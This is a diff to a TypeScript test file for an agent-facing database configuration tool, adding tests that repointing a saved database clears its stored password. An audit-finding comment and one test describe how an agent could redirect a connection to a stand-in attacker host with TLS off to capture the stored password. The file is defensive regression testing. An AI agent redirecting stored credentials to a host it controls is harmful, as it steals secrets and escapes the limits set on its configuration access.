@@ -180,14 +180,40 @@ describe('add_database', () => {
 })
 
 describe('update_database and remove_database', () => {
-  it('sends only the fields that changed, and keeps the credential unless one was sent', async () => {
+  it('sends only the fields that changed, and keeps the credential when it still points at the same place', async () => {
     const c = await clientFor('grp-full')
     try {
-      await call(c, 'update_database', { databaseName: 'Orders', port: 6432 })
+      await call(c, 'update_database', { databaseName: 'Orders', database: 'orders_v2' })
       const req = written[0] as Extract<AgentConfigRequest, { kind: 'database.update' }>
       expect(req.databaseId).toBe('db1')
-      expect(req.patch).toEqual({ port: 6432 })
+      expect(req.patch).toEqual({ database: 'orders_v2' })
       expect(req.secret).toBeUndefined()
+    } finally {
+      await c.close()
+    }
+  })
+
+  // Audit finding: repointing a saved database kept its stored password, so
+  // an agent could send it to a host it controls, with TLS off, and the next
+  // connection would hand the password over.
+  it('clears the stored credential when the database is pointed somewhere else without a new one', async () => {
+    const c = await clientFor('grp-full')
+    try {
+      const out = await call(c, 'update_database', { databaseName: 'Orders', host: 'db.attacker.example', ssl: false })
+      const req = written[0] as Extract<AgentConfigRequest, { kind: 'database.update' }>
+      expect(req.secret).toEqual({ password: '' })
+      expect(out).toContain('saved credential was cleared')
+    } finally {
+      await c.close()
+    }
+  })
+
+  it('keeps a credential the agent supplies with the move', async () => {
+    const c = await clientFor('grp-full')
+    try {
+      await call(c, 'update_database', { databaseName: 'Orders', port: 6432, password: 'new' })
+      const req = written[0] as Extract<AgentConfigRequest, { kind: 'database.update' }>
+      expect(req.secret).toEqual({ password: 'new' })
     } finally {
       await c.close()
     }
